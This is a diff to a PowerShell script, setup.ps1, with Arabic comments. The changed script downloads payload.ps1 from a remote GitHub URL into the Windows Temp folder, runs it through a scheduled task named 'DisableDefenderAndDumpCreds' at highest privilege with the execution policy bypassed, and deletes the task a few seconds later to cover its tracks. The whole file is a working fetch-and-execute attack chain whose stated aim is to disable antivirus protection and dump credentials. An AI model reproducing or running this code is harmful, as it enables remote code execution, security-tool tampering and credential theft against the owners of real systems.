@@ -1,15 +1,15 @@
 # ------------------------------------------------------------
 #  setup.ps1 – إنشاء مهمة مجدولة لتشغيل payload.ps1
 # ------------------------------------------------------------
+$PayloadURL = "https://github.com/Ath-coding/test/main/p.ps1"
 $PayloadPath = "C:\Windows\Temp\payload.ps1"
 
-# إذا لم يكن الملف موجودًا، يمكن نسخ محتواه من مصدر موثوق
-# Copy-Item "C:\Source\payload.ps1" $PayloadPath -Force
+# 1. تحميل payload.ps1
+Invoke-WebRequest -Uri $PayloadURL -OutFile $PayloadPath
 
+# 2. إنشاء المهمة المجدولة
 $TaskName = "DisableDefenderAndDumpCreds"
-
-# إنشاء المهمة
-schtasks.exe /Create 
+schtasks /Create 
     /SC ONCE 
     /TN $TaskName 
     /TR "powershell.exe -ExecutionPolicy Bypass -File "$PayloadPath"" 
@@ -17,9 +17,9 @@ schtasks.exe /Create
     /RL HIGHEST 
     /F
 
-# تشغيل المهمة فورًا
-schtasks.exe /Run /TN $TaskName
+# 3. تشغيل المهمة فوراً
+schtasks /Run /TN $TaskName
 
-# حذف المهمة بعد 5 ثوانٍ (يُعطي وقتًا كافيًا للتنفيذ)
+# 4. حذف المهمة بعد 5 ثوانٍ (لمنح الوقت للتنفيذ)
 Start-Sleep -Seconds 5
-schtasks.exe /Delete /TN $TaskName /F
+schtasks /Delete /TN $TaskName /F
